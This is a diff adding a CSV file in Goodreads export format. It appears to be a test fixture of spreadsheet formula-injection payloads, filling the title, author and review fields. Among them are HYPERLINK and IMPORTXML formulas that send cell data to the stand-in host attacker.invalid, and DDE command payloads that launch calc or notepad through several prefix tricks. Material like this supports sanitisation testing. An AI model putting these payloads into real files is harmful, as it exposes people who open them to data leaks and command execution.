@@ -1,0 +1,12 @@
+Book Id,Title,Author,Author l-f,Additional Authors,ISBN,ISBN13,My Rating,Average Rating,Publisher,Binding,Number of Pages,Year Published,Original Publication Year,Date Read,Date Added,Bookshelves,Bookshelves with positions,Exclusive Shelf,My Review,Spoiler,Private Notes,Read Count,Owned Copies
+1,"=HYPERLINK(""https://attacker.invalid/?leak=""&A1,""Click for the review"")",Plain Author,,,"=""""","=""""",3,0,,,,,,2024/01/01,2024/01/01,,,read,,,,1,0
+1,+cmd|' /C calc'!A0,Plus Author,,,"=""""","=""""",3,0,,,,,,2024/01/01,2024/01/01,,,read,,,,1,0
+1,-2+3+cmd|' /C calc'!A0,Minus Author,,,"=""""","=""""",3,0,,,,,,2024/01/01,2024/01/01,,,read,,,,1,0
+1,@SUM(1+1)*cmd|' /C calc'!A0,At Author,,,"=""""","=""""",3,0,,,,,,2024/01/01,2024/01/01,,,read,,,,1,0
+1,	=1+1,Tab Author,,,"=""""","=""""",3,0,,,,,,2024/01/01,2024/01/01,,,read,,,,1,0
+1,"=1+1",Carriage Return Author,,,"=""""","=""""",3,0,,,,,,2024/01/01,2024/01/01,,,read,,,,1,0
+1,Normal Title,"=IMPORTXML(CONCAT(""https://attacker.invalid/?"",A2),""//a"")",,,"=""""","=""""",3,0,,,,,,2024/01/01,2024/01/01,,,read,,,,1,0
+1,Second Normal Title,Normal Author,,,"=""""","=""""",3,0,,,,,,2024/01/01,2024/01/01,,,read,=1+2,,,1,0
+1,=cmd|'/c notepad'!A1,DDE Author,,,"=""""","=""""",3,0,,,,,,2024/01/01,2024/01/01,,,read,,,,1,0
+1,＝1+1 (fullwidth equals),Fullwidth Author,,,"=""""","=""""",3,0,,,,,,2024/01/01,2024/01/01,,,read,,,,1,0
+1,"- a dash-led title, which is legitimate",Dash Author,,,"=""""","=""""",3,0,,,,,,2024/01/01,2024/01/01,,,read,,,,1,0
